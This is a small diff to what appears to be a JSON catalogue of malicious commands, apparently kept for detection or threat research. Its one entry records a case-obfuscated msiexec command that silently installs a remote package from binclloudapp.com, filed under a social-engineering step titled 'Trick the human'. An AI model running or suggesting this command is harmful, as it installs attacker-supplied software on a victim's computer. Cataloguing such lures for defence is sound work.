@@ -17,7 +17,7 @@
   {
    "kind": "command",
    "platform": "windows",
-   "raw": "C:\\WINDOWS\\system32\\mSiexeC.EXe -PaCkAGe http:\\\\binclloudapp.com\\temp\\..\\ValidationID\\..\\466943 /q",
+   "raw": "C:\\WINDOWS\\system32\\mSiexeC.EXe -PaCkAGe http:\\binclloudapp.com\\temp\\..\\ValidationID\\..\\466943 /q",
    "program": "msiexec.exe",
    "section": "Step one: Trick the human"
   },
